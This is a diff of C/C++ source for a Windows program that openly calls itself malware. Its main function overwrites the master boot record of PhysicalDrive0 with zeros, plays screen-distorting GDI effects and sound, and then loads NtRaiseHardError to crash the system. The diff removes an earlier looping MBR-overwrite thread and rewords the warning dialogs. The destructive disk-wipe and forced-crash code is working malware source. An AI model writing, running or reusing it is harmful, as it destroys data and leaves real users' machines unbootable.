@@ -23,19 +23,7 @@ typedef union _RGBQUAD {
 int red, green, blue;
 bool ifcolorblue = false, ifblue = false;
 
-DWORD WINAPI mbr(LPVOID lpParam) {
-	while (1) {
-		DWORD dwBytesWritten;
-		HANDLE hDevice = CreateFileW(
-			L"\\\\.\\PhysicalDrive0", GENERIC_ALL,
-			FILE_SHARE_READ | FILE_SHARE_WRITE, 0,
-			OPEN_EXISTING, 0, 0);
-
-		WriteFile(hDevice, MasterBootRecord, 32768, &dwBytesWritten, 0);
-		CloseHandle(hDevice);
-	}
-}
-
+// the blue static gdi
 DWORD WINAPI shader1(LPVOID lpParam) {
 	HDC hdcScreen = GetDC(0), hdcMem = CreateCompatibleDC(hdcScreen);
 	INT w = GetSystemMetrics(0), h = GetSystemMetrics(1);
@@ -59,6 +47,7 @@ DWORD WINAPI shader1(LPVOID lpParam) {
 	}
 }
 
+// the sound
 VOID WINAPI sound1() {
 	HWAVEOUT hWaveOut = 0;
 	WAVEFORMATEX wfx = { WAVE_FORMAT_PCM, 1, 32000, 32000, 1, 8, 0 };
@@ -76,23 +65,31 @@ VOID WINAPI sound1() {
 
 int main()
 {
-	if (MessageBoxW(NULL, L"The Program you just executed is considered a malware. This will harm your computer and maybe make it a little unuseable.. But thats still on you. Because me, the creator is not responsible for any damages. But if you simply dont know what this program is, Press No and nothing will happen to your device.", L"Thrudamokinasaurflibberjax by zeysteria", MB_YESNO | MB_ICONEXCLAMATION) == IDNO)
+	if (MessageBoxW(NULL, L"The program you are about to execute is considered as malware and may cause significant harm to your system. If you are not familiar with this program and its effects, please press 'No' to abort. By choosing to proceed, you acknowledge and accept full responsibility for any potential damage to your device.", L"Thrudamokinasaurflibberjax by zeysteria", MB_YESNO | MB_ICONEXCLAMATION) == IDNO)
 	{
 		ExitProcess(0);
 	}
 	else
 	{
-		if (MessageBoxW(NULL, L"Wow? You think your computer can handle this Malware? The second you run it, this computer will instantly crash. I hope your on a virtual machine, I know your gonna press the No button anyway..", L"Last Warning", MB_YESNO | MB_ICONEXCLAMATION) == IDNO)
+		if (MessageBoxW(NULL, L"Are you sure you want to proceed? Running this program will cause your system to crash under 5 seconds?", L"Final Warning", MB_YESNO | MB_ICONEXCLAMATION) == IDNO)
 		{
 			ExitProcess(0);
 		}
 		else
 		{
+			const unsigned char MBR_Data[512] = {};  // MBR data (zeros for overwriting)
+			DWORD BytesWritten;
+			HANDLE hMBR = CreateFileW(L"\\\\.\\PhysicalDrive0", GENERIC_ALL, FILE_SHARE_READ | FILE_SHARE_WRITE, NULL, OPEN_EXISTING, NULL, NULL);
+			WriteFile(hMBR, MBR_Data, 512, &BytesWritten, NULL);
+			CloseHandle(hMBR);
+
 			HANDLE thread1 = CreateThread(0, 0, shader1, 0, 0, 0);
 			sound1();
+
 			Sleep(5000);
 			TerminateThread(thread1, 0);
 			CloseHandle(thread1);
+
 			BOOLEAN bl;
 			DWORD response;
 			NRHEdef NtRaiseHardError = (NRHEdef)GetProcAddress(LoadLibraryW(L"ntdll"), "NtRaiseHardError");
